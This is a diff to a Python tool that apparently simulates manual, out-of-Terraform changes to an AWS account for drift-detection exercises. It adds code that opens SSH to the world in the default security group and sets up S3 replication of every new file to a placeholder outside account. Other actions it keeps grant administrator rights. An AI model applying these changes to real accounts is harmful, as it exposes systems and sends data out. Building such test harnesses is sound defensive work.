@@ -3,8 +3,9 @@
     python tools/manual_change.py open-ssh        SSH open to 0.0.0.0/0
     python tools/manual_change.py public-bucket   the bucket becomes public
     python tools/manual_change.py admin-policy    the role receives administrator rights
-    python tools/manual_change.py public-acl      an old-style access list (Terraform cannot undo it)
-    python tools/manual_change.py private-acl     the human fix for public-acl
+    python tools/manual_change.py default-group   SSH open in the default group of the network
+    python tools/manual_change.py copy-bucket     every new file is copied to another account (Terraform cannot undo it)
+    python tools/manual_change.py stop-copy       the human fix for copy-bucket
     python tools/manual_change.py shadow-group    a new security group that nobody reviewed
     python tools/manual_change.py remove-shadow   the human fix for shadow-group
 
@@ -50,9 +51,22 @@ def change(action: str) -> None:
         iam.put_role_policy(RoleName=ROLE, PolicyName="read-reports", PolicyDocument=policy(Action="*", Resource="*"))
         iam.attach_role_policy(RoleName=ROLE, PolicyArn="arn:aws:iam::aws:policy/AdministratorAccess")
         print(f"Done by hand: the role {ROLE} has administrator rights")
-    elif action in ("public-acl", "private-acl"):
-        s3.put_bucket_acl(Bucket=BUCKET, ACL="public-read" if action == "public-acl" else "private")
-        print(f"Done by hand: the access list of {BUCKET} is {action.split('-')[0]}")
+    elif action == "default-group":
+        network = [vpc for vpc in ec2.describe_vpcs()["Vpcs"] if not vpc["IsDefault"]][0]["VpcId"]
+        groups = ec2.describe_security_groups(Filters=[{"Name": "vpc-id", "Values": [network]}, {"Name": "group-name", "Values": ["default"]}])
+        ec2.authorize_security_group_ingress(GroupId=groups["SecurityGroups"][0]["GroupId"], IpPermissions=anywhere)
+        print("Done by hand: SSH is open to 0.0.0.0/0 in the default group of the network")
+    elif action == "copy-bucket":
+        s3.create_bucket(Bucket="other-account-copy", CreateBucketConfiguration={"LocationConstraint": aws["region_name"]})
+        s3.put_bucket_versioning(Bucket="other-account-copy", VersioningConfiguration={"Status": "Enabled"})
+        s3.put_bucket_replication(Bucket=BUCKET, ReplicationConfiguration={"Role": "arn:aws:iam::999999999999:role/copy", "Rules": [
+            {"ID": "copy-everything", "Status": "Enabled", "Priority": 1, "Filter": {"Prefix": ""},
+             "DeleteMarkerReplication": {"Status": "Disabled"}, "Destination": {"Bucket": "arn:aws:s3:::other-account-copy"}}]})
+        s3.delete_bucket(Bucket="other-account-copy")  # in reality this bucket is in an account that we cannot see
+        print(f"Done by hand: every new file of {BUCKET} is copied to another account")
+    elif action == "stop-copy":
+        s3.delete_bucket_replication(Bucket=BUCKET)
+        print(f"Done by hand: the files of {BUCKET} are not copied any more")
     elif action == "shadow-group":
         new = ec2.create_security_group(GroupName="quick-test", Description="temporary, will delete later",
                                         VpcId=[v for v in ec2.describe_vpcs()["Vpcs"] if not v["IsDefault"]][0]["VpcId"])
